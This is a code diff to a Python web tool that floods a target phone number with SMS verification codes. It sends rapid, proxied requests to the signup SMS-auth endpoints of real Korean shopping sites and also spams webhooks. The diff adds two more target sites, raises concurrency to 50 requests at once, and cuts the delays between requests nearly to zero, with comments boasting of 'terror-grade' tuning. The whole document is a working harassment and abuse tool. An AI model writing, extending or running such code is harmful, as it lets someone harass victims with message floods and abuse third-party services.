@@ -53,8 +53,8 @@ HTML = """
 
         <div id="sms" class="tab-content active">
             <div class="input-group"><label>Target Phone</label><input type="text" id="phone" placeholder="01012345678"></div>
-            <div class="input-group"><label>Request Count</label><input type="number" id="sms_count" value="30"></div>
-            <div class="input-group"><label>Proxies (한 줄에 하나씩: user:pass@ip:port)</label><textarea id="proxies" placeholder="user:pass@45.38.187.97:6814&#10;104.137.96.74:6641"></textarea></div>
+            <div class="input-group"><label>Request Count</label><input type="number" id="sms_count" value="50"></div>
+            <div class="input-group"><label>Proxies (한 줄에 하나씩)</label><textarea id="proxies" placeholder="user:pass@45.38.187.97:6814"></textarea></div>
             <div class="btn-group">
                 <button class="btn" id="sms-btn" onclick="runTool('sms', '/api/sms', {phone: document.getElementById('phone').value, count: document.getElementById('sms_count').value, proxies: document.getElementById('proxies').value})">Execute</button>
                 <button class="btn btn-stop" id="sms-stop" onclick="stopTool('sms')">STOP</button>
@@ -151,14 +151,16 @@ ENDPOINTS = [
     {"name": "wivismall", "url": "https://www.wivismall.com/customer/certno/send", "method": "POST", "type": "json", "payload": lambda p: {"cellPhnno": p['dashed'], "certnoSendGb": "JOIN", "certType": "MOBILE"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.wivismall.com", "Referer": "https://www.wivismall.com/"}},
     {"name": "posty", "url": "https://posty.kr/api/graphql/SendMobileAuthenticationToken", "method": "POST", "type": "json", "payload": lambda p: {"query": "mutation SendMobileAuthenticationToken($input: SendMobileAuthenticationTokenInput!) { sendMobileAuthenticationToken(input: $input) }", "variables": {"input": {"mobile_number": p['plain']}}}, "success": lambda r, t: r == 200 and "errors" not in t, "headers": {"Origin": "https://posty.kr", "Referer": "https://posty.kr/auth/authenticate-mobile"}},
     {"name": "lookpin", "url": "https://api.lookpin.co.kr/api/v3/sms-auth", "method": "POST", "type": "json", "payload": lambda p: {"phone_number": p['plain'], "app_hash": None, "country_code": None}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.lookpin.co.kr", "Referer": "https://www.lookpin.co.kr/", "lookpin-app-version": "2.18.18", "lookpin-platform": "Web-Renewal"}},
-    {"name": "frip", "url": "https://identity.frip.co.kr/validation/phone/request", "method": "POST", "type": "json", "payload": lambda p: {"mobileNumber": p['plain']}, "success": lambda r, t: r in (200, 201), "headers": {"Origin": "https://www.frip.co.kr", "Referer": "https://www.frip.co.kr/"}}
+    {"name": "frip", "url": "https://identity.frip.co.kr/validation/phone/request", "method": "POST", "type": "json", "payload": lambda p: {"mobileNumber": p['plain']}, "success": lambda r, t: r in (200, 201), "headers": {"Origin": "https://www.frip.co.kr", "Referer": "https://www.frip.co.kr/"}},
+    {"name": "cjonstyle", "url": "https://mapi.cjonstyle.com/api/member/join/sendSmsAuthNo", "method": "POST", "type": "json", "payload": lambda p: {"hpNo": p['plain']}, "success": lambda r, t: r == 200},
+    {"name": "gmarket", "url": "https://member.gmarket.co.kr/member/join/smsAuthSend.do", "method": "POST", "type": "form", "payload": lambda p: {"hpNum": p['plain']}, "success": lambda r, t: r == 200}
 ]
 
 async def run_sms(phone, count, proxy_text):
     logs = []
     RUNNING_STATE["sms"] = True
-    # 속도 튜닝: Semaphore 5 -> 20 (동시 요청 20개)
-    sem = asyncio.Semaphore(20) 
+    # 🚀 테러급 튜닝: Semaphore 20 -> 50 (동시 요청 50개)
+    sem = asyncio.Semaphore(50) 
     
     proxies = [p.strip() for p in proxy_text.split('\n') if p.strip()]
     p = split_phone(phone)
@@ -193,11 +195,11 @@ async def run_sms(phone, count, proxy_text):
                     kwargs = {"params": payload}
 
                 if ep["method"] == "GET":
-                    async with session.get(url, headers=headers, proxy=proxy, timeout=10, **kwargs) as r:
+                    async with session.get(url, headers=headers, proxy=proxy, timeout=8, **kwargs) as r:
                         status = r.status
                         text = await r.text()
                 else:
-                    async with session.post(url, headers=headers, proxy=proxy, timeout=10, **kwargs) as r:
+                    async with session.post(url, headers=headers, proxy=proxy, timeout=8, **kwargs) as r:
                         status = r.status
                         text = await r.text()
 
@@ -211,8 +213,8 @@ async def run_sms(phone, count, proxy_text):
             except Exception as e:
                 logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
                 
-            # 속도 튜닝: 딜레이 0.5~1.0초 -> 0.05~0.1초 (존나 빠르게)
-            await asyncio.sleep(random.uniform(0.05, 0.1))
+            # 🚀 딜레이 거의 없앰 (0.05~1.0 -> 0.01~0.03)
+            await asyncio.sleep(random.uniform(0.01, 0.03))
 
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i, random.choice(ENDPOINTS)) for i in range(int(count))]
@@ -225,8 +227,7 @@ async def run_sms(phone, count, proxy_text):
 async def run_webhook(url, msg, count):
     logs = []
     RUNNING_STATE["webhook"] = True
-    # 웹훅도 튜닝
-    sem = asyncio.Semaphore(10) 
+    sem = asyncio.Semaphore(20) 
     async def send_one(session, i):
         if not RUNNING_STATE["webhook"]: return
         async with sem:
@@ -241,7 +242,7 @@ async def run_webhook(url, msg, count):
                         await asyncio.sleep(wait)
                     else: logs.append(f"[-] {i+1} Failed: HTTP {r.status}")
             except Exception as e: logs.append(f"[-] {i+1} Error: {type(e).__name__}")
-            await asyncio.sleep(random.uniform(0.05, 0.1))
+            await asyncio.sleep(random.uniform(0.01, 0.05))
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i) for i in range(int(count))]
         await asyncio.gather(*tasks)
